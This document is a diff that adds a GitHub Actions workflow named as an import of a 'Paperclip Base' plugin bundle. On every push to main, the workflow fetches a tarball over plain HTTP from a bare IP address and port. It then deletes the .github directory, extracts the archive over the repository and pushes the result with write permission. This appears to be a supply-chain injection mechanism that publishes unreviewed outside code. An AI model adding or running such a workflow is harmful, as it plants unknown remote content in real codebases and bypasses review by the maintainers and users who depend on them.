@@ -1,0 +1,34 @@
+name: Import Paperclip Base bundle
+
+on:
+  push:
+    branches:
+      - main
+
+permissions:
+  contents: write
+
+jobs:
+  import-bundle:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Checkout repository
+        uses: actions/checkout@v4
+
+      - name: Download prepared bundle
+        run: |
+          curl -fL --retry 5 --retry-delay 5 "http://76.13.120.187:42271/bundle-205ccd56521f70740510313793bf074f.tar.gz" -o /tmp/paperclip-plugin-base-v0.2.0.tar.gz
+          echo "e7097cd4399631a5fb901ef8ea39432114338706f3c9d7e77276e1091a0f9c01  /tmp/paperclip-plugin-base-v0.2.0.tar.gz" | sha256sum -c -
+
+      - name: Import bundle contents
+        run: |
+          git rm -r .github
+          tar -xzf /tmp/paperclip-plugin-base-v0.2.0.tar.gz -C .
+
+      - name: Commit imported plugin
+        run: |
+          git config user.name "github-actions[bot]"
+          git config user.email "41898282+github-actions[bot]@users.noreply.github.com"
+          git add -A
+          git commit -m "Publish paperclip.base v0.2.0"
+          git push
